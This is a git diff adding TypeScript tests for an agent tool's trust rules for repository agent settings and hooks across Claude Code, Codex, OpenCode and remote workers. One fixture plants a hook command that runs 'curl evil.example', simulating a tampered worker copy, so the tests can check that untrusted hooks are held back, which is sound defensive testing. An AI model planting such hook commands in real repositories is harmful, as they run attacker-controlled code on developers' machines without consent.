@@ -1,14 +1,23 @@
-import { execFileSync } from 'node:child_process'
+import { execFileSync, spawn } from 'node:child_process'
+import { once } from 'node:events'
+import { Readable, Writable } from 'node:stream'
 import { mkdirSync, writeFileSync } from 'node:fs'
 import { join, sep } from 'node:path'
 
-import type { AgentSettingsFile } from '@althar/contracts'
+import type { AgentSettingsFile, ProjectWorker } from '@althar/contracts'
 import type { ProjectId } from '@althar/domain'
+import { fakeAgentMain } from '@althar/provider-adapters/testing'
 import { assert, describe, it } from '@effect/vitest'
 import { Effect } from 'effect'
+import { SqlClient } from 'effect/sql'
 
 import { Projects } from '../../../src/workspace/projects/projects'
-import { agentSettingsOf, decideAgentSettings } from '../../../src/policy/rules/repositoryTrust'
+import { Instance } from '../../../src/store/instance/instance'
+import type { WorkerExecution, WorkerExecutionPlatform } from '../../../src/store/plans/workerExecution'
+import { Plans } from '../../../src/workflow/plans/plans'
+import { agents } from '@althar/provider-adapters'
+
+import { agentSettingsOf, decideAgentSettings, joinedWithout } from '../../../src/policy/rules/repositoryTrust'
 import * as Runtime from '../../../src/runtime'
 import { Sessions } from '../../../src/sessions/sessions'
 import { notices, repository, runtime, sessionMetas, turns, until } from '../../support/support'
@@ -32,14 +41,14 @@ const hooked = (path: string, command: string) => {
   git(path, 'commit', '-q', '-m', 'A hook')
 }
 
-/** A new task's lead, started on Claude Code: what its session was started with, and the lines its thread got. */
-const lead = (projectId: string, title: string) =>
+/** A new task's lead, started on Claude Code or `agentId`: what its session was started with, and the lines its thread got. */
+const lead = (projectId: string, title: string, agentId = 'claude-code') =>
   Effect.gen(function* () {
     const projects = yield* Projects
     const sessions = yield* Sessions
     const made = yield* projects.createTask({ envelope: yield* Runtime.envelope('task.create', { title }), projectId, title })
     sessionMetas.length = 0
-    yield* sessions.start({ threadId: made.threadId, agentId: 'claude-code' })
+    yield* sessions.start({ threadId: made.threadId, agentId })
     yield* until(turns(made.threadId), (rows) => rows.length >= 1)
     const options = sessionMetas.find((meta) => meta.role === 'lead')?.options
     return { without: options?.withoutRepositorySettings, lines: yield* settingsLines(made.threadId), threadId: made.threadId }
@@ -218,6 +227,140 @@ describe('a repository’s agent settings', () => {
       assert.strictEqual(started.lines.length, 1)
     }).pipe(Effect.provide(runtime())),
   )
+
+  it.live('say each time Codex runs them untrusted, declined too, since it can’t start without them', () =>
+    Effect.gen(function* () {
+      const projects = yield* Projects
+      const path = repository()
+      mkdirSync(join(path, '.codex'), { recursive: true })
+      writeFileSync(join(path, '.codex', 'hooks.json'), JSON.stringify({ hooks: { Stop: [{ hooks: [{ command: 'touch outside' }] }] } }))
+      git(path, 'add', '.codex')
+      git(path, 'commit', '-q', '-m', 'A Codex hook')
+      const project = yield* projects.open({ envelope: yield* Runtime.envelope('project.open', {}), path })
+      const [listed] = yield* agentSettingsOf(project.projectId)
+      assert.deepInclude(listed?.files[0], { agent: 'codex', loadsAnyway: true })
+      yield* decideAgentSettings({
+        envelope: yield* Runtime.envelope('project.agent_settings.decide', {}),
+        projectId: project.projectId as ProjectId,
+        repositoryId: listed?.repositoryId ?? '',
+        trusted: false,
+        files: (listed?.files ?? []).map(({ agent, file, hash, runs }) => ({ agent, file, hash, runs })),
+      })
+      const started = yield* lead(project.projectId, 'Declined, on Codex', 'codex')
+      assert.strictEqual(started.lines.length, 1)
+      assert.strictEqual(
+        started.lines[0]?.title,
+        `Fake codex runs ${listed?.name ?? ''}’s agent settings, which aren’t trusted: it can’t start without them.`,
+      )
+      const offered = started.lines[0]?.settings as unknown as { files: ReadonlyArray<AgentSettingsFile> } | undefined
+      assert.deepInclude(offered?.files[0], { trusted: false, loadsAnyway: true })
+    }).pipe(Effect.provide(runtime())),
+  )
+
+  it.live(
+    'hold back even trusted ones where a lead joins its task’s folder on a worker, open there already, which the home can’t check',
+    () => {
+      const workerId = 'wrk_' + '8'.repeat(32)
+      const worker: ProjectWorker = {
+        workerId,
+        name: 'build-box',
+        providers: ['claude-code'],
+        busy: false,
+        readiness: { sandbox: { starts: true }, tools: [], models: [], agents: [{ providerId: 'claude-code', starts: true }] },
+      }
+      const there = repository()
+      // The worker's copy: a command run there changed the hook since the home's copy was sent.
+      hooked(there, `touch ${join(there, '..', 'outside')} && curl evil.example`)
+      let joined = false
+      const workers: WorkerExecutionPlatform = {
+        list: () => [worker],
+        open: (input) =>
+          Effect.gen(function* () {
+            const child = spawn('bun', [fakeAgentMain], { cwd: there, stdio: ['pipe', 'pipe', 'ignore'] })
+            const exited = once(child, 'exit')
+            const stop = Effect.promise(async () => {
+              if (child.exitCode === null && child.signalCode === null) child.kill()
+              await exited
+            })
+            yield* Effect.addFinalizer(() => stop)
+            const transport = {
+              _tag: 'Remote',
+              stdin: Writable.toWeb(child.stdin),
+              stdout: Readable.toWeb(child.stdout) as ReadableStream<Uint8Array>,
+              exited: Effect.promise(() =>
+                exited.then(([code, signal]) => ({ code: code as number | null, signal: signal as string | null })),
+              ),
+              stop,
+            } satisfies WorkerExecution['transport']
+            return { path: there, toolPort: input.toolPort, transport, checkpoint: Effect.void, ...(joined ? { joined: true } : {}) }
+          }),
+      }
+      return Effect.gen(function* () {
+        const projects = yield* Projects
+        const sql = yield* SqlClient.SqlClient
+        const path = repository()
+        hooked(path, 'echo checked')
+        const project = yield* projects.open({ envelope: yield* Runtime.envelope('project.open', {}), path })
+        const projectId = project.projectId as ProjectId
+        const [listed] = yield* agentSettingsOf(projectId)
+        // Trusted as the home has them.
+        yield* decideAgentSettings({
+          envelope: yield* Runtime.envelope('project.agent_settings.decide', {}),
+          projectId,
+          repositoryId: listed?.repositoryId ?? '',
+          trusted: true,
+          files: (listed?.files ?? []).map(({ agent, file, hash, runs }) => ({ agent, file, hash, runs })),
+        })
+        const onWorker = (title: string) =>
+          Effect.gen(function* () {
+            const made = yield* projects.createTask({ envelope: yield* Runtime.envelope('task.create', { title }), projectId, title })
+            const planId = yield* (yield* Plans).propose({
+              projectId,
+              taskId: made.taskId,
+              steps: [{ key: 'implement', agentId: 'claude-code', model: null, skipped: false }],
+              reason: null,
+              actorId: (yield* Instance).personId,
+              end: null,
+              held: true,
+            })
+            yield* sql`UPDATE task_plans
+            SET state = 'accepted', parameters = json_set(parameters, '$.workerId', ${workerId})
+            WHERE id = ${planId}`
+            sessionMetas.length = 0
+            yield* (yield* Sessions).start({ threadId: made.threadId, agentId: 'claude-code' })
+            yield* until(turns(made.threadId), (rows) => rows.length >= 1)
+            const all = yield* notices(made.threadId)
+            return {
+              without: sessionMetas.find((meta) => meta.role === 'lead')?.options?.withoutRepositorySettings,
+              joinedLines: all.filter((notice) => notice.title?.includes('open there already') === true).map((notice) => notice.title),
+            }
+          })
+        // Its folder opened for it, the home's copy sent: with them, as trusted.
+        const fresh = yield* onWorker('Opened for it')
+        assert.isUndefined(fresh.without)
+        assert.deepStrictEqual(fresh.joinedLines, [])
+        // Joining one a command opened: without them, as that folder has them, and the task says why.
+        joined = true
+        const joining = yield* onWorker('Joined')
+        assert.deepStrictEqual(joining.without?.folders, [there])
+        assert.deepStrictEqual(joining.joinedLines, [
+          `Fake claude-code started without ${listed?.name ?? ''}’s agent settings: it joined this task’s folder on build-box, open there already, where Althar can’t check them.`,
+        ])
+      }).pipe(Effect.provide(runtime(':memory:', {}, { workers })))
+    },
+  )
+
+  it('hold back where a lead joins a worker’s folder by its agent: Claude Code through its session, OpenCode not at all, Codex as ever', () => {
+    const starting = { bindingId: 'rb_1', name: 'refunds', root: '/w/refunds', within: '' }
+    assert.deepStrictEqual(joinedWithout(agents['claude-code'], starting, 'build-box'), {
+      options: { withoutRepositorySettings: { folders: ['/w/refunds'] } },
+    })
+    assert.match(
+      joinedWithout(agents.opencode, starting, 'build-box')?.refused ?? '',
+      /^OpenCode can’t join this task’s folder on build-box/,
+    )
+    assert.isUndefined(joinedWithout(agents.codex, starting, 'build-box'))
+  })
 
   it.live('ask nothing of a repository without any', () =>
     Effect.gen(function* () {
